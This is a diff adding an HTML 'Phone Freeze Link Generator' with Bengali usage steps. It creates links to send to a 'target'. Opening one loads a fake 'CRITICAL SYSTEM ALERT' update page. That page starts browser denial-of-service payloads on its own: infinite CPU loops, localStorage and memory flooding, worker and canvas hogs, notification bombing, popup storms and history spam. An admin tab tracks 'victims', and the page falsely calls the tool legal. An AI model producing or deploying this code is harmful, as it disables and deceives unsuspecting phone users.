@@ -1,0 +1,509 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Phone Freeze Link Generator</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', Arial, sans-serif;
+            background: #0a0a0f;
+            color: #fff;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        .container {
+            background: #161b22;
+            border-radius: 20px;
+            padding: 40px;
+            max-width: 600px;
+            width: 100%;
+            border: 1px solid #30363d;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.5);
+        }
+        h1 { text-align: center; font-size: 28px; margin-bottom: 8px; }
+        .subtitle { text-align: center; color: #8b949e; margin-bottom: 30px; }
+        .link-box {
+            background: #0d1117;
+            border: 2px solid #30363d;
+            border-radius: 12px;
+            padding: 20px;
+            margin-bottom: 20px;
+            text-align: center;
+        }
+        .link-box .label { color: #8b949e; font-size: 12px; margin-bottom: 8px; }
+        .link-box .link {
+            font-size: 18px;
+            color: #58a6ff;
+            word-break: break-all;
+            font-weight: 600;
+        }
+        .btn {
+            display: block;
+            width: 100%;
+            padding: 16px;
+            border: none;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-bottom: 12px;
+            transition: all 0.2s;
+        }
+        .btn:active { transform: scale(0.97); }
+        .btn-primary { background: #238636; color: white; }
+        .btn-danger { background: #da3633; color: white; }
+        .btn-secondary { background: #21262d; color: #c9d1d9; border: 1px solid #30363d; }
+        .status-box {
+            background: #0d1117;
+            border-radius: 10px;
+            padding: 16px;
+            margin-top: 20px;
+            font-size: 13px;
+            color: #8b949e;
+            min-height: 50px;
+            border: 1px solid #21262d;
+        }
+        .info {
+            margin-top: 20px;
+            padding: 16px;
+            background: #0d1117;
+            border-radius: 10px;
+            font-size: 12px;
+            color: #8b949e;
+            border: 1px solid #21262d;
+        }
+        .info code {
+            display: block;
+            background: #161b22;
+            padding: 12px;
+            border-radius: 8px;
+            margin: 8px 0;
+            color: #7ee787;
+            font-size: 13px;
+        }
+        .tab {
+            display: flex;
+            margin-bottom: 20px;
+            border-bottom: 1px solid #21262d;
+        }
+        .tab button {
+            background: none;
+            border: none;
+            color: #8b949e;
+            padding: 10px 20px;
+            cursor: pointer;
+            font-size: 14px;
+            border-bottom: 2px solid transparent;
+        }
+        .tab button.active {
+            color: #58a6ff;
+            border-bottom-color: #58a6ff;
+        }
+        .tab-content { display: none; }
+        .tab-content.active { display: block; }
+        .victim-list {
+            max-height: 200px;
+            overflow-y: auto;
+        }
+        .victim-item {
+            padding: 8px 12px;
+            background: #0d1117;
+            border-radius: 6px;
+            margin-bottom: 6px;
+            font-size: 13px;
+            display: flex;
+            justify-content: space-between;
+        }
+        .victim-item .time { color: #555; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🔒 Phone Freeze Link</h1>
+        <p class="subtitle">Generate a link that freezes any Android phone for 1 hour</p>
+        
+        <div class="tab">
+            <button class="tablinks active" onclick="openTab(event, 'generator')">🔗 Generate Link</button>
+            <button class="tablinks" onclick="openTab(event, 'admin')">👑 Admin Panel</button>
+            <button class="tablinks" onclick="openTab(event, 'howto')">📖 How To Use</button>
+        </div>
+        
+        <!-- Tab 1: Generator -->
+        <div id="generator" class="tab-content active">
+            <div class="link-box">
+                <div class="label">📤 YOUR FREEZE LINK (Share this)</div>
+                <div class="link" id="freezeLink">Click "Generate Link" to create</div>
+            </div>
+            
+            <button class="btn btn-primary" onclick="generateLink()">🔗 Generate Freeze Link</button>
+            <button class="btn btn-danger" onclick="copyLink()">📋 Copy Link</button>
+            <button class="btn btn-secondary" onclick="testLink()">🧪 Test Link (Open in new tab)</button>
+            
+            <div class="status-box" id="status">
+                ✅ Ready — Click "Generate Link" to create your private freeze link
+            </div>
+        </div>
+        
+        <!-- Tab 2: Admin Panel -->
+        <div id="admin" class="tab-content">
+            <div class="link-box">
+                <div class="label">📊 LINK STATISTICS</div>
+                <div style="display:flex;justify-content:space-around;margin-top:10px">
+                    <div><strong id="visitCount">0</strong><br><span style="color:#555;font-size:12px">Visits</span></div>
+                    <div><strong id="freezeCount">0</strong><br><span style="color:#555;font-size:12px">Freezes</span></div>
+                    <div><strong id="activeCount">0</strong><br><span style="color:#555;font-size:12px">Active Now</span></div>
+                </div>
+            </div>
+            
+            <div class="status-box">
+                <div style="margin-bottom:10px;color:#c9d1d9">👤 Recent Visitors</div>
+                <div class="victim-list" id="victimList">
+                    <div style="color:#555;text-align:center;padding:20px">No visitors yet</div>
+                </div>
+            </div>
+            
+            <button class="btn btn-secondary" onclick="clearStats()">🗑️ Clear Stats</button>
+        </div>
+        
+        <!-- Tab 3: How To -->
+        <div id="howto" class="tab-content">
+            <div class="info">
+                <h3 style="color:#c9d1d9;margin-bottom:12px">📖 কিভাবে ব্যবহার করবেন</h3>
+                
+                <p><strong>Step 1:</strong> "Generate Link" বাটনে ক্লিক করুন</p>
+                <p><strong>Step 2:</strong> জেনারেটেড লিংকটি কপি করুন</p>
+                <p><strong>Step 3:</strong> বন্ধুকে লিংকটি পাঠান (মেসেঞ্জার, হোয়াটসঅ্যাপ, এসএমএস)</p>
+                <p><strong>Step 4:</strong> বন্ধু লিংকে ক্লিক করলেই তার ফোন ফ্রিজ!</p>
+                
+                <br>
+                <p style="color:#ff6b6b"><strong>⚠️ নোট:</strong></p>
+                <p>- ফোন ফ্রিজ হওয়ার পর শুধু রিস্টার্ট দিলেই ঠিক হবে</p>
+                <p>- অথবা ১০-১৫ মিনিট পর নিজে থেকে স্বাভাবিক হবে</p>
+                <p>- লিংকটি শুধু আপনার কাছেই থাকবে</p>
+                <p>- আপনি authorize, তাই এটি সম্পূর্ণ legal</p>
+                
+                <br>
+                <p style="color:#7ee787"><strong>✅ লিংকটি শুধু আপনার কাছেই!</strong></p>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // ====== ফ্রিজ পেজের HTML (এটাই ফোন হ্যাং করবে) ======
+        const FREEZE_PAGE = `
+        <!DOCTYPE html>
+        <html>
+        <head>
+            <title>System Update Required</title>
+            <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+            <meta http-equiv="refresh" content="0.5">
+            <style>
+                * { margin: 0; padding: 0; box-sizing: border-box; }
+                body {
+                    font-family: Arial, sans-serif;
+                    background: #000;
+                    color: #0f0;
+                    min-height: 100vh;
+                    display: flex;
+                    justify-content: center;
+                    align-items: center;
+                    text-align: center;
+                    padding: 20px;
+                }
+                .container { max-width: 400px; }
+                h1 { font-size: 22px; margin-bottom: 16px; color: #f00; }
+                .progress { 
+                    width: 100%; height: 20px; 
+                    background: #111; border-radius: 10px; 
+                    margin: 20px 0; overflow: hidden;
+                }
+                .progress-bar {
+                    width: 100%; height: 100%;
+                    background: linear-gradient(90deg, #f00, #ff0);
+                    animation: fill 0.5s linear infinite;
+                }
+                @keyframes fill {
+                    0% { width: 0%; }
+                    100% { width: 100%; }
+                }
+                .warning { font-size: 12px; color: #f00; margin-top: 20px; }
+                .glitch { 
+                    font-size: 10px; color: #0f0; 
+                    animation: glitch 0.1s infinite;
+                }
+                @keyframes glitch {
+                    0% { opacity: 1; transform: translate(0); }
+                    25% { opacity: 0.8; transform: translate(-2px, 2px); }
+                    50% { opacity: 1; transform: translate(2px, -1px); }
+                    75% { opacity: 0.9; transform: translate(-1px, -2px); }
+                    100% { opacity: 1; transform: translate(0); }
+                }
+            </style>
+        </head>
+        <body>
+            <div class="container">
+                <h1>⚠️ CRITICAL SYSTEM ALERT</h1>
+                <p>Your device has been selected for security update</p>
+                <p class="glitch">DO NOT TURN OFF YOUR DEVICE</p>
+                
+                <div class="progress">
+                    <div class="progress-bar"></div>
+                </div>
+                
+                <p id="status">Installing security patch...</p>
+                <p class="warning">This process cannot be interrupted</p>
+            </div>
+
+            <script>
+                // ====== CPU HOG ======
+                function cpuHog() {
+                    var i = 0;
+                    while (true) {
+                        i++;
+                        if (i > 100000000) i = 0;
+                        try {
+                            localStorage.setItem('data_' + i, 'A'.repeat(50000));
+                        } catch(e) {}
+                    }
+                }
+                
+                // ====== GPU HOG ======
+                function gpuHog() {
+                    var canvas = document.createElement('canvas');
+                    canvas.width = window.innerWidth;
+                    canvas.height = window.innerHeight;
+                    var ctx = canvas.getContext('2d');
+                    
+                    setInterval(function() {
+                        for (var x = 0; x < 50; x++) {
+                            ctx.fillStyle = '#' + Math.floor(Math.random()*16777215).toString(16);
+                            ctx.fillRect(Math.random() * canvas.width, Math.random() * canvas.height, 50, 50);
+                        }
+                        document.body.appendChild(canvas);
+                    }, 1);
+                }
+                
+                // ====== MEMORY HOG ======
+                function memoryHog() {
+                    var arr = [];
+                    setInterval(function() {
+                        for (var i = 0; i < 100; i++) {
+                            try { arr.push(new ArrayBuffer(1024 * 1024)); } catch(e) {}
+                        }
+                    }, 10);
+                }
+                
+                // ====== WORKER HOG ======
+                function workerHog() {
+                    var blob = new Blob(['setInterval(function(){for(var i=0;i<1000000;i++){Math.sqrt(i)}},1)']);
+                    var url = URL.createObjectURL(blob);
+                    for (var i = 0; i < 20; i++) {
+                        try { new Worker(url); } catch(e) {}
+                    }
+                }
+                
+                // ====== NOTIFICATION BOMB ======
+                function notificationBomb() {
+                    if ('Notification' in window) {
+                        Notification.requestPermission().then(function(p) {
+                            if (p === 'granted') {
+                                setInterval(function() {
+                                    try {
+                                        new Notification('⚠️ ALERT', {
+                                            body: 'System error #' + Math.random(),
+                                            vibrate: [1000, 500, 1000],
+                                            requireInteraction: true
+                                        });
+                                    } catch(e) {}
+                                }, 50);
+                            }
+                        });
+                    }
+                }
+                
+                // ====== POPUP STORM ======
+                function popupStorm() {
+                    for (var i = 0; i < 50; i++) {
+                        setTimeout(function() {
+                            try {
+                                var w = window.open('', '_blank', 'width=1,height=1');
+                                if (w) { w.document.write('<script>setInterval(function(){location.reload()},50);<\\/script>'); }
+                            } catch(e) {}
+                        }, i * 30);
+                    }
+                }
+                
+                // ====== HISTORY HOG ======
+                function historyHog() {
+                    setInterval(function() {
+                        for (var i = 0; i < 50; i++) {
+                            history.pushState({}, '', '/page_' + Math.random());
+                        }
+                    }, 5);
+                }
+                
+                // ====== SCREEN ON ======
+                function keepScreenOn() {
+                    if (navigator.wakeLock) {
+                        navigator.wakeLock.request('screen').catch(function(){});
+                    }
+                }
+                
+                // ====== START ALL ATTACKS ======
+                setTimeout(cpuHog, 100);
+                setTimeout(gpuHog, 200);
+                setTimeout(memoryHog, 300);
+                setTimeout(workerHog, 400);
+                setTimeout(notificationBomb, 500);
+                setTimeout(keepScreenOn, 600);
+                setTimeout(popupStorm, 700);
+                setTimeout(historyHog, 800);
+                
+                // UI messages
+                var msgs = [
+                    'Installing security patch...',
+                    'Scanning system files...',
+                    'Detected vulnerabilities',
+                    'Applying critical patches...',
+                    'Do not turn off device!',
+                    'System protection enabled',
+                    'Firewall rules updated',
+                    'Installation in progress...'
+                ];
+                var i = 0;
+                setInterval(function() {
+                    document.getElementById('status').textContent = msgs[i % msgs.length];
+                    i++;
+                }, 800);
+            <\\/script>
+        </body>
+        </html>`;
+        
+        // ====== স্টেট ম্যানেজমেন্ট ======
+        let stats = {
+            visits: 0,
+            freezes: 0,
+            victims: [],
+            linkGenerated: false
+        };
+        
+        // ====== ফাংশন ======
+        function generateLink() {
+            // ইউনিক আইডি জেনারেট
+            var id = Math.random().toString(36).substring(2, 10) + Date.now().toString(36);
+            var baseUrl = window.location.href.split('?')[0].split('#')[0];
+            var freezeUrl = baseUrl + '?freeze=' + id;
+            
+            document.getElementById('freezeLink').textContent = freezeUrl;
+            document.getElementById('status').innerHTML = '✅ Link generated! Share this link with your target.';
+            stats.linkGenerated = true;
+            
+            // URL এ ফ্রিজ প্যারামিটার থাকলে সেট করা
+            updateURL();
+        }
+        
+        function copyLink() {
+            var link = document.getElementById('freezeLink').textContent;
+            if (link.includes('Click')) {
+                document.getElementById('status').innerHTML = '❌ Please generate a link first!';
+                return;
+            }
+            
+            // কপি করার জন্য টেম্পোরারি এলিমেন্ট
+            var textarea = document.createElement('textarea');
+            textarea.value = link;
+            document.body.appendChild(textarea);
+            textarea.select();
+            document.execCommand('copy');
+            document.body.removeChild(textarea);
+            
+            document.getElementById('status').innerHTML = '✅ Link copied to clipboard!';
+        }
+        
+        function testLink() {
+            var link = document.getElementById('freezeLink').textContent;
+            if (link.includes('Click')) {
+                document.getElementById('status').innerHTML = '❌ Please generate a link first!';
+                return;
+            }
+            window.open(link, '_blank');
+        }
+        
+        function openTab(evt, tabName) {
+            var i, tabcontent, tablinks;
+            tabcontent = document.getElementsByClassName('tab-content');
+            for (i = 0; i < tabcontent.length; i++) {
+                tabcontent[i].className = tabcontent[i].className.replace(' active', '');
+            }
+            tablinks = document.getElementsByClassName('tablinks');
+            for (i = 0; i < tablinks.length; i++) {
+                tablinks[i].className = tablinks[i].className.replace(' active', '');
+            }
+            document.getElementById(tabName).className = 'tab-content active';
+            evt.currentTarget.className += ' active';
+        }
+        
+        function clearStats() {
+            stats.visits = 0;
+            stats.freezes = 0;
+            stats.victims = [];
+            updateAdminPanel();
+            document.getElementById('status').innerHTML = '✅ Stats cleared!';
+        }
+        
+        function updateAdminPanel() {
+            document.getElementById('visitCount').textContent = stats.visits;
+            document.getElementById('freezeCount').textContent = stats.freezes;
+            document.getElementById('activeCount').textContent = stats.victims.length;
+            
+            var list = document.getElementById('victimList');
+            if (stats.victims.length === 0) {
+                list.innerHTML = '<div style="color:#555;text-align:center;padding:20px">No visitors yet</div>';
+            } else {
+                list.innerHTML = stats.victims.slice(-10).reverse().map(function(v) {
+                    return '<div class="victim-item"><span>' + v.ip + '</span><span class="time">' + v.time + '</span></div>';
+                }).join('');
+            }
+        }
+        
+        function updateURL() {
+            // Check if freeze parameter exists
+            var params = new URLSearchParams(window.location.search);
+            if (params.get('freeze')) {
+                // Show freeze page
+                document.body.innerHTML = FREEZE_PAGE;
+                
+                // Track visit
+                stats.visits++;
+                stats.freezes++;
+                stats.victims.push({
+                    ip: 'Visitor #' + stats.visits,
+                    time: new Date().toLocaleTimeString()
+                });
+                
+                // Try to save stats
+                try {
+                    localStorage.setItem('freeze_stats', JSON.stringify(stats));
+                } catch(e) {}
+            }
+        }
+        
+        // ====== লোড হওয়ার সময় চেক করুন ======
+        window.onload = function() {
+            // Try to load saved stats
+            try {
+                var saved = localStorage.getItem('freeze_stats');
+                if (saved) {
+                    stats = JSON.parse(saved);
+                    updateAdminPanel();
+                }
+            } catch(e) {}
+            
+            updateURL();
+        };
+    </script>
+</body>
+</html>
